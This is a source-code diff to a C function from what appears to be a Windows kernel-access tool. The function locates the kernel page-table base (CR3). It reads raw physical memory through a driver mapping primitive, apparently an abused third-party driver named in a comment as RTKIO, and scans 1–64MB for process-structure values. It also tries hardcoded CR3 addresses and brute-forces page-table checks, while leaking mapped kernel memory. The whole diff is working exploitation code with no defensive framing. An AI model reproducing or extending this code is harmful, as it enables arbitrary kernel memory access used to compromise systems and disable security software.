@@ -1559,112 +1559,79 @@ static ULONG_PTR MapPhysRegion(ULONG_PTR physAddr, ULONG size)
 
 static ULONG_PTR FindDTB(void)
 {
-    ULONG mapCalls = 0, tested = 0;
+    ULONG tested = 0;
     #define DTB_MAX_CANDIDATES 256
 
     ULONG_PTR candidates[DTB_MAX_CANDIDATES];
     ULONG nCand = 0;
 
-    /* Determine largest chunk size the driver can MAP (try 4MB, 2MB, 1MB, 256KB, 64KB) */
-    static const ULONG trySizes[] = { 0x400000, 0x200000, 0x100000, 0x40000, 0x10000 };
-    ULONG chunkSize = 0;
-    for (int t = 0; t < 5; t++) {
-        ULONG_PTR probe = MapPhysRegion(0x100000, trySizes[t]);
-        mapCalls++;
-        if (probe) { chunkSize = trySizes[t]; break; }
-    }
-    if (!chunkSize) { LogFail(L"DTB: MAP failed at all chunk sizes"); return 0; }
-    LogInfo(L"DTB: using %uKB chunks (%lu maps for 16MB)", chunkSize/1024, 0xF00000/chunkSize);
-
-    /* Phase 1: collect unique DTB candidates from physical memory (NO validation yet) */
-    ULONG_PTR scanEnd = 0x1000000ULL; /* 16MB */
-    for (ULONG_PTR chunk = 0x100000; chunk < scanEnd; chunk += chunkSize) {
-        ULONG mapSz = (ULONG)((chunk + chunkSize <= scanEnd) ? chunkSize : (scanEnd - chunk));
-        ULONG_PTR chunkVA = MapPhysRegion(chunk, mapSz);
-        if (!chunkVA) { LogInfo(L"DTB: MAP fail at %llX", (ULONG64)chunk); continue; }
-        mapCalls++;
-        __try {
-            for (ULONG pageOff = 0; pageOff < mapSz; pageOff += 0x1000) {
-                PUCHAR page = (PUCHAR)(chunkVA + pageOff);
-                for (ULONG off = 0; off < 0x1000 - 0x200; off += 8) {
-                    if (off + 0x28 + 8 > 0x1000) continue;
-                    ULONG_PTR c = *(PULONG_PTR)(page + off + 0x28);
-                    if (!c || (c & 0xFFF) || c > 0x800000000ULL) continue;
-                    BOOL dup = FALSE;
-                    for (ULONG i = 0; i < nCand; i++) { if (candidates[i] == c) { dup = TRUE; break; } }
-                    if (!dup && nCand < DTB_MAX_CANDIDATES) candidates[nCand++] = c;
-                }
-            }
-        } __except(EXCEPTION_EXECUTE_HANDLER) { continue; }
-    }
-    LogInfo(L"DTB: collected %lu unique candidates (%lu maps)", nCand, mapCalls);
-
-    /* Phase 2: test each unique candidate (QuickPML4Check + ValidateDTB) */
-    for (ULONG i = 0; i < nCand; i++) {
-        if (!QuickPML4Check(candidates[i])) continue;
-        mapCalls++;
-        if (ValidateDTB(candidates[i])) {
-            LogOk(L"DTB found: CR3=%llX (candidate %lu/%lu, %lu maps)",
-                (ULONG64)candidates[i], i+1, nCand, mapCalls);
-            return candidates[i];
+    /* Strategy 1: try common DTB addresses first (cheapest — ~15 ValidateDTB calls) */
+    LogInfo(L"DTB: trying common CR3 values...");
+    static const ULONG_PTR commonDTBs[] = {
+        0x1AA000, 0x1AB000, 0x1AC000, 0x1AD000, 0x1AE000, 0x1AF000,
+        0x1A0000, 0x1A1000, 0x1A2000, 0x1A3000, 0x1A4000, 0x1A5000,
+        0x1B0000, 0x1B1000, 0x1B2000, 0x1B3000, 0x1B4000, 0x1B5000,
+        0x1C0000, 0x1D0000, 0x1E0000, 0x1F0000,
+        0x200000, 0x210000, 0x220000, 0x230000, 0x240000, 0x250000,
+        0x300000, 0x400000, 0x500000, 0x600000, 0x700000, 0x800000,
+        0x6E4000, 0x7EC000, 0x900000, 0xA00000,
+    };
+    for (int i = 0; i < sizeof(commonDTBs)/sizeof(commonDTBs[0]); i++) {
+        tested++;
+        if (ValidateDTB(commonDTBs[i])) {
+            LogOk(L"DTB found at common address %llX (tested %lu)", (ULONG64)commonDTBs[i], tested);
+            return commonDTBs[i];
         }
     }
-    LogInfo(L"DTB: no match in 1-16MB, extending to 64MB...");
+    LogInfo(L"DTB: common addresses failed (%lu tested), scanning physical memory...", tested);
 
-    /* Phase 3: extend scan to 64MB if not found */
-    for (ULONG_PTR chunk = 0x1000000; chunk < 0x4000000ULL; chunk += chunkSize) {
-        ULONG mapSz = (ULONG)((chunk + chunkSize <= 0x4000000ULL) ? chunkSize : (0x4000000ULL - chunk));
-        ULONG_PTR chunkVA = MapPhysRegion(chunk, mapSz);
-        if (!chunkVA) continue;
-        mapCalls++;
-        __try {
-            for (ULONG pageOff = 0; pageOff < mapSz; pageOff += 0x1000) {
-                PUCHAR page = (PUCHAR)(chunkVA + pageOff);
-                for (ULONG off = 0; off < 0x1000 - 0x200; off += 8) {
-                    if (off + 0x28 + 8 > 0x1000) continue;
-                    ULONG_PTR c = *(PULONG_PTR)(page + off + 0x28);
-                    if (!c || (c & 0xFFF) || c > 0x800000000ULL) continue;
-                    BOOL dup = FALSE;
-                    for (ULONG j = 0; j < nCand; j++) { if (candidates[j] == c) { dup = TRUE; break; } }
-                    if (dup) continue;
-                    if (!QuickPML4Check(c)) continue;
-                    mapCalls++;
-                    if (ValidateDTB(c)) {
-                        LogOk(L"DTB found: CR3=%llX (%lu maps)", (ULONG64)c, mapCalls);
-                        return c;
-                    }
-                }
+    /* Strategy 2: scan physical memory via PhysRead — read each 4KB page into local buffer,
+       scan for EPROCESS DTB-like values at offset 0x28 from every 8-byte boundary.
+       PhysRead uses 4KB MAP per new page (the only size RTKIO supports for RAM).
+       Scan in stages to limit leaked kernel VA (~4KB per MAP, never unmapped). */
+    static const struct { ULONG_PTR start; ULONG_PTR end; } stages[] = {
+        { 0x100000,  0x400000  },  /* 1MB-4MB: System EPROCESS usually here */
+        { 0x400000,  0x1000000 },  /* 4MB-16MB */
+        { 0x1000000, 0x4000000 },  /* 16MB-64MB (last resort) */
+    };
+    UCHAR pageBuf[0x1000];
+    for (int s = 0; s < 3; s++) {
+        ULONG_PTR stagePages = (stages[s].end - stages[s].start) / 0x1000;
+        LogInfo(L"DTB: scanning %llX-%llX (%lu pages)...",
+            (ULONG64)stages[s].start, (ULONG64)stages[s].end, (ULONG)stagePages);
+        for (ULONG_PTR addr = stages[s].start; addr < stages[s].end; addr += 0x1000) {
+            if (!PhysRead(addr, pageBuf, 0x1000)) continue;
+            for (ULONG off = 0; off + 0x28 + 8 <= 0x1000; off += 8) {
+                ULONG_PTR c = *(PULONG_PTR)(pageBuf + off + 0x28);
+                if (!c || (c & 0xFFF) || c > 0x800000000ULL) continue;
+                BOOL dup = FALSE;
+                for (ULONG i = 0; i < nCand; i++) { if (candidates[i] == c) { dup = TRUE; break; } }
+                if (!dup && nCand < DTB_MAX_CANDIDATES) candidates[nCand++] = c;
             }
-        } __except(EXCEPTION_EXECUTE_HANDLER) { continue; }
+        }
+        LogInfo(L"DTB: stage %d done, %lu unique candidates so far", s+1, nCand);
+
+        /* Test new candidates from this stage */
+        for (ULONG i = 0; i < nCand; i++) {
+            if (ValidateDTB(candidates[i])) {
+                LogOk(L"DTB found: CR3=%llX (stage %d, %lu candidates)", (ULONG64)candidates[i], s+1, nCand);
+                return candidates[i];
+            }
+        }
     }
 
-    /* Strategy 2: brute-force — every page-aligned address IS a PML4 candidate */
-    LogInfo(L"DTB: brute-force PML4 scan (1MB-32MB)...");
-    for (ULONG_PTR addr = 0x100000; addr < 0x2000000ULL; addr += 0x1000) {
+    /* Strategy 3: brute-force — try every page-aligned address as PML4 directly */
+    LogInfo(L"DTB: brute-force PML4 check (1MB-8MB)...");
+    for (ULONG_PTR addr = 0x100000; addr < 0x800000ULL; addr += 0x1000) {
         if (!QuickPML4Check(addr)) continue;
         tested++;
         if (ValidateDTB(addr)) {
-            LogOk(L"DTB found via PML4 brute-force at %llX (tested %lu)", (ULONG64)addr, tested);
+            LogOk(L"DTB found via brute-force at %llX (tested %lu)", (ULONG64)addr, tested);
             return addr;
         }
     }
 
-    /* Strategy 3: common low DTB values */
-    LogInfo(L"DTB: trying common CR3 values...");
-    static const ULONG_PTR commonDTBs[] = {
-        0x1AA000, 0x1AB000, 0x1AC000, 0x1AD000,
-        0x1A0000, 0x1B0000, 0x1C0000, 0x1D0000,
-        0x1E0000, 0x1F0000, 0x200000, 0x300000,
-        0x6E4000, 0x7EC000, 0x800000,
-    };
-    for (int i = 0; i < sizeof(commonDTBs)/sizeof(commonDTBs[0]); i++) {
-        if (ValidateDTB(commonDTBs[i])) {
-            LogOk(L"DTB found at common address %llX", (ULONG64)commonDTBs[i]);
-            return commonDTBs[i];
-        }
-    }
-
-    LogFail(L"DTB not found after all strategies (tested %lu candidates)", tested);
+    LogFail(L"DTB not found after all strategies (%lu candidates, %lu tested)", nCand, tested);
     return 0;
 }
 
